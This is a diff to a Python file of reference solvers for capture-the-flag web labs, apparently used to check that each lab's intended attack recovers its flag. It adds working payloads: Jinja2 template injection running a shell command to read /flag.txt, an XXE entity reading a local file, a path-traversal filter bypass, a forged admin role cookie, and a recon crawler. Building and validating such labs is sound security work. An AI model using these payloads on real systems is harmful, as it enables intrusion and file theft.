@@ -1,4 +1,5 @@
-"""Reference solvers for the labs fixed in Phase 7 (standard library only).
+"""Reference solvers for the labs fixed in Phase 7 and for the labs that had no exploit probe
+(standard library only).
 
 Each solver runs the intended attack against a lab and prints what it recovered (the flag).
 Used by exploit-probes.sh, which runs this file in a throw-away python container that shares the
@@ -13,6 +14,7 @@ decides whether the printed flag is right (it hashes it against the instance's f
 import base64
 import codecs
 import http.client
+import json
 import re
 import sys
 import urllib.parse
@@ -194,12 +196,73 @@ def test_dup_b(ip):
 # --- Uploaded (reviewed) lab fixed in Phase 7 ---------------------------------------------------
 
 def reviewed_ssti(ip):
+    """Jinja2 SSTI to RCE (CyberReport Studio and its uploaded variants share /preview)."""
     payload = "{{ cycler.__init__.__globals__.os.popen('cat /flag.txt').read() }}"
     _, _, body = post(ip, "/preview", {"analyst": "a", "title": "t", "template": payload})
     print(body.decode("utf-8", "replace"))
 
 
+# --- Labs that worked at baseline but had no exploit probe (added after Phase 7) ----------------
+
+def endpoint_enumeration(ip):
+    """Recon as a player does: follow the paths leaked by robots.txt, sitemap.xml and HTML
+    comments/links (breadth-first, same host only) until a page returns the flag."""
+    seen, queue = set(), ["/", "/robots.txt", "/sitemap.xml"]
+    path_re = re.compile(r"(?:Disallow:\s*|Allow:\s*|href=[\"']|<loc>(?:https?://[^/<]+)?|<!--[^>]*?)(/[A-Za-z0-9_./-]*)")
+    while queue and len(seen) < 60:
+        path = queue.pop(0)
+        if path in seen:
+            continue
+        seen.add(path)
+        try:
+            body = get(ip, path).decode("utf-8", "replace")
+        except Exception:  # noqa: BLE001 - 404s and the like are part of recon
+            continue
+        if FLAG_RE.search(body):
+            print(f"found at {path}: {body}")
+            return
+        found = [p.rstrip(".") for p in path_re.findall(body)]
+        # An API index lists its endpoints relative to itself ({"endpoints": ["/debug", ...]}).
+        try:
+            found += [path.rstrip("/") + ep for ep in json.loads(body).get("endpoints", [])]
+        except (ValueError, AttributeError):
+            pass
+        queue += [p for p in found if p not in seen]
+    raise RuntimeError(f"flag not found after {len(seen)} paths: {sorted(seen)}")
+
+
+def security_headers_audit(ip):
+    # The role lives in a client-side cookie without integrity: log in as guest, then forge it.
+    _, headers, _ = post(ip, "/login", {})
+    cookie = next((v for k, v in headers.items() if k.lower() == "set-cookie"), "")
+    if "role=guest" not in cookie:
+        raise RuntimeError(f"no guest role cookie: {cookie!r}")
+    conn = http.client.HTTPConnection(ip, 80, timeout=TIMEOUT)
+    conn.request("GET", "/admin", headers={"Cookie": "role=admin"})
+    print(conn.getresponse().read().decode("utf-8", "replace"))
+
+
+def xxe_file_disclosure(ip):
+    xml = ('<?xml version="1.0"?><!DOCTYPE f [<!ENTITY x SYSTEM "file:///flag.txt">]>'
+           "<factura><cliente>&x;</cliente></factura>")
+    conn = http.client.HTTPConnection(ip, 80, timeout=TIMEOUT)
+    conn.request("POST", "/import", xml, {"Content-Type": "application/xml"})
+    print(conn.getresponse().read().decode("utf-8", "replace"))
+
+
+def portal_aurelia(ip):
+    # The filter removes "../" once (not recursively): "....//" becomes "../".
+    print(get(ip, "/ver?doc=....//....//flag.txt").decode("utf-8", "replace"))
+
+
 SOLVERS = {
+    "endpoint-enumeration": endpoint_enumeration,
+    "security-headers-audit": security_headers_audit,
+    "xxe-file-disclosure": xxe_file_disclosure,
+    "ssti-template-vault": reviewed_ssti,
+    "reviewed-agua-cyberreport-studio-ssti-bf4f0ab4": reviewed_ssti,
+    "reviewed-cyberreport-studio-de14f621": reviewed_ssti,
+    "reviewed-portal-de-documentos-aurelia-85827ecf": portal_aurelia,
     "reviewed-web-server-side-template-injection-4f07742e": reviewed_ssti,
     "blind-sqli-1": blind_sqli_1,
     "blind-sqli-dark-side": blind_sqli_dark_side,
